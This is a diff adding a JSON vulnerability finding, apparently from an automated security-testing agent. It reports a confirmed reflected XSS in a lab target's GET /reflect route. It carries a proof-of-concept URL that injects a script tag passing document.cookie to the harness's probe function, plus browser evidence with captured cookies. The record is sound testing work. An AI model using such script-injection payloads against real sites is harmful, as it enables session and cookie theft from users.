@@ -1,0 +1,56 @@
+{
+  "id": "20261212-153000-a1b2-003",
+  "class": "xss",
+  "title": "Reflected XSS in GET /reflect q parameter",
+  "severity": "medium",
+  "cwe": "CWE-79",
+  "location": {
+    "file": "app/app.py",
+    "line": 141,
+    "route": "GET /reflect"
+  },
+  "poc": {
+    "requests": [
+      {
+        "method": "GET",
+        "url": "http://zt-target:5000/reflect?q=%3Cscript%3Ewindow.__zt_xss_probe(document.cookie)%3C%2Fscript%3E",
+        "headers": {
+          "User-Agent": [
+            "zerotrust-attacker/0.x"
+          ],
+          "Accept": [
+            "*/*"
+          ]
+        }
+      }
+    ],
+    "notes": "The probe is the oracle's own function; the agent supplied only the injection point."
+  },
+  "confirmation": {
+    "verdict": "confirmed",
+    "evidence": [
+      {
+        "kind": "browser",
+        "description": "victim Chrome ran the injected probe with this visit's zt_canary cookie; the request below is the GET the browser sent (the agent's method, body and headers are never sent)",
+        "request": {
+          "method": "GET",
+          "url": "http://zt-target:5000/reflect?q=%3Cscript%3Ewindow.__zt_xss_probe(document.cookie)%3C%2Fscript%3E",
+          "headers": {
+            "Cookie": [
+              "zt_canary=vc-71e2a09d; session=eyJ1c2VyIjoidmljdGltIn0.ZtVq9w.k3J1"
+            ],
+            "User-Agent": [
+              "Mozilla/5.0 (X11; Linux x86_64) HeadlessChrome/131.0.0.0"
+            ]
+          }
+        },
+        "proxy_log_ref": "px-000057"
+      },
+      {
+        "kind": "replay",
+        "description": "reproduced on a freshly reset and re-seeded target, confirmed by the browser oracle"
+      }
+    ]
+  },
+  "specialist": "exploit-xss"
+}
